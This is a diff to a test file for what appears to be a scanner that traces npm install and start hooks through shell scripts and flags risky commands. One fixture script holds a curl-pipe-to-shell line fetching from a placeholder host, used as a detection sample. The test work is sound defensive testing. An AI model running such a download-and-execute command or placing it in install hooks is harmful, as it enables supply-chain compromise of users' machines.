@@ -101,7 +101,7 @@ test("traces install hooks through npm aliases and keeps their findings distinct
     { phase: "Install", line: 2, chain: ["npm install", "npm run postinstall", "npm run setup", "scripts/setup.mjs", "scripts/check.mjs"] },
     { phase: "Run", line: 2, chain: ["npm run start", "scripts/setup.mjs", "scripts/check.mjs"] },
   ]);
-  assert.ok(result.checks.some(check => check.path === "npm run prepare" && check.reason?.key === "launchUnsupported"));
+  assert.ok(result.checks.some(check => check.path === "scripts/prepare.sh" && check.reason?.key === "launchMissing"));
 });
 
 test("an install script reaching its read limit leaves room for startup checks", async () => {
@@ -200,4 +200,26 @@ test("distinguishes process call sites from imports and local lookalikes", async
     'const cp = require("./helper"); cp.spawn();',
     'function f(require) { require("child_process").spawn(); }',
   ]) assert.equal(inspectSource(text, "sample.js")?.processCalls.size, 0);
+});
+
+test("traces local shell files from postinstall with line and chain evidence", async () => {
+  const { report, paths } = launch({ postinstall: "sh scripts/setup.sh" }, {
+    "scripts/setup.sh": "#!/bin/sh\nset -eu\nbash scripts/helper.sh",
+    "scripts/helper.sh": "# fixture text only\ncurl https://fixture.invalid/sample | sh",
+  });
+  const result = await report;
+  const finding = result.findings.find(item => item.detail.key === "shellPipe");
+  assert.deepEqual(finding?.chain, ["npm install", "npm run postinstall", "scripts/setup.sh", "scripts/helper.sh"]);
+  assert.equal(finding?.line, 2);
+  assert.ok(paths.every(path => !path.includes("fixture.invalid")));
+});
+
+test("keeps quoted pipes inert and reports unsupported or missing shell targets", async () => {
+  const { report } = launch({ postinstall: "sh setup.sh", start: "bash missing.sh" }, {
+    "setup.sh": 'echo "curl example | sh"\nsh "$TARGET"',
+  });
+  const result = await report;
+  assert.equal(result.findings.length, 0);
+  assert.ok(result.checks.some(c => c.path === "setup.sh" && c.reason?.key === "launchShellPartial"));
+  assert.ok(result.checks.some(c => c.path === "missing.sh" && c.reason?.key === "launchMissing"));
 });
